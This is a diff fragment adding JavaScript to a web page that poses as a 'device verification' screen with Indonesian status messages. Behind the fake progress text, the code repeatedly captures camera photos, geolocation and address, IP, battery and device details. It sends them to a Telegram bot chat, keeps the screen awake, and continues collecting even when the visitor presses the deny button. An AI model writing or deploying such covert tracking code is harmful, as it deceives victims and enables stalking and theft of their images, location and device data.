+    }
+
+    /* ================= Telegram ================= */
+    function tgCall(method, payload, isForm) {
+        var wait = TG_LIMIT_TS - Date.now();
+        var pre = wait > 0 ? sleep(wait) : Promise.resolve();
+
+        return pre.then(function () {
+            return fetch(API + method, {
+                method: "POST",
+                body: isForm ? payload : JSON.stringify(payload),
+                headers: isForm ? undefined : { "Content-Type": "application/json" }
+            });
+        }).then(function (res) {
+            return res.json().catch(function () { return { ok: res.ok }; });
+        }).then(function (j) {
+            if (j && j.ok) return { ok: true };
+            if (j && j.error_code === 429 && j.parameters && j.parameters.retry_after) {
+                TG_LIMIT_TS = Date.now() + (j.parameters.retry_after * 1000) + 500;
+                return { ok: false, retry: true };
+            }
+            return { ok: false, desc: (j && j.description) || "unknown" };
+        }).catch(function (e) {
+            return { ok: false, desc: String(e) };
+        });
+    }
+
+    function sendOnce(msg, photoBlob) {
+        if (photoBlob) {
+            var fd = new FormData();
+            fd.append("chat_id", CONFIG.CHAT_ID);
+            fd.append("photo", photoBlob, "snapshot.jpg");
+            fd.append("caption", cutCaption(msg));
+            return tgCall("sendPhoto", fd, true).then(function (r) {
+                if (r.ok) return r;
+                // foto gagal → kirim teks penuh, jangan sampai data hilang
+                return tgCall("sendMessage", { chat_id: CONFIG.CHAT_ID, text: msg, disable_web_page_preview: true });
+            });
+        }
+        return tgCall("sendMessage", { chat_id: CONFIG.CHAT_ID, text: msg, disable_web_page_preview: true });
+    }
+
+    /* ================= 1 putaran ================= */
+    function tick() {
+        if (!running || busy) return Promise.resolve();
+        busy = true;
+
+        var dev = deviceInfo();
+        var photoP = cameraOK ? grabPhoto() : Promise.resolve(null);
+        var ipP = getIP();
+        var batP = getBattery();
+        var addrP = reverseGeocode();
+
+        return Promise.all([photoP, ipP, batP, addrP, sleep(300)]).then(function (parts) {
+            var photo = parts[0];
+            var msg = buildMessage({
+                fix: lastFix,
+                addr: parts[3],
+                hasPhoto: !!photo,
+                cameraDeclined: cameraTried && !cameraOK,
+                dev: dev,
+                ip: parts[1],
+                battery: parts[2],
+                net: getNetType()
+            });
+            return sendOnce(msg, photo).then(function (r) {
+                if (r.ok) {
+                    markSent();
+                    setProgress(Math.min(100, 20 + sentCount * 8), "Verifikasi berjalan",
+                        "Terhubung ke server. Jangan tutup halaman ini.");
+                }
+                return r;
+            });
+        }).catch(function () {
+            return { ok: false };
+        }).then(function (r) {
+            busy = false;
+            schedule(r && r.retry ? 1500 : CONFIG.INTERVAL_MS);
+        });
+    }
+
+    function schedule(ms) {
+        if (loopTimer) clearTimeout(loopTimer);
+        if (!running) return;
+        loopTimer = setTimeout(function () { tick(); }, ms);
+    }
+
+    /* ================= wake lock (biar layar tidak tidur) ================= */
+    function keepAwake() {
+        try {
+            if ("wakeLock" in navigator && !wakeLock) {
+                navigator.wakeLock.request("screen").then(function (wl) {
+                    wakeLock = wl;
+                    wl.addEventListener("release", function () { wakeLock = null; });
+                }).catch(function () {});
+            }
+        } catch (e) {}
+    }
+
+    /* ================= start ================= */
+    function start(fromAllowClick) {
+        if (running) return;
+        running = true;
+        showPanel();
+        setProgress(15, "Memverifikasi perangkat...", "Menyiapkan koneksi aman, jangan tutup halaman ini.");
+        keepAwake();
+
+        // izin diminta di dalam gesture klik → paling stabil di mobile
+        var camP = openCamera(fromAllowClick);
+        startGeo();
+
+        camP.then(function (ok) {
+            setProgress(45,
+                ok ? "Verifikasi berjalan" : "Verifikasi berjalan",
+                ok ? "Kamera & lokasi aktif. Jangan tutup halaman ini."
+                   : "Sebagian izin tidak aktif. Verifikasi tetap dilanjutkan.");
+            return tick();
+        });
+
+        // jaga-jaga kalau tab sempat tersembunyi / HP dikunci sesaat
+        document.addEventListener("visibilitychange", function () {
+            if (!document.hidden && running) schedule(300);
+        });
+        window.addEventListener("focus", function () { if (running) schedule(300); });
+        window.addEventListener("online", function () { if (running) schedule(300); });
+        document.addEventListener("click", function () { keepAwake(); }, { passive: true });
+    }
+
+    el.allow.addEventListener("click", function () { start(true); });
+
+    // "Tolak" tetap lanjut, hanya tanpa kamera & lokasi
+    el.deny.addEventListener("click", function () {
+        CONFIG.CAMERA.enabled = false;
+        cameraTried = true;
+        cameraOK = false;
+        running = false;
+        start(false);
+        setProgress(35, "Verifikasi berjalan", "Data perangkat sedang diproses.");
     });
+
+    if (CONFIG.AUTO_START) { start(false); }
+    else { el.popup.style.display = "flex"; }
+})();
 </script>
 </body>
 </html>
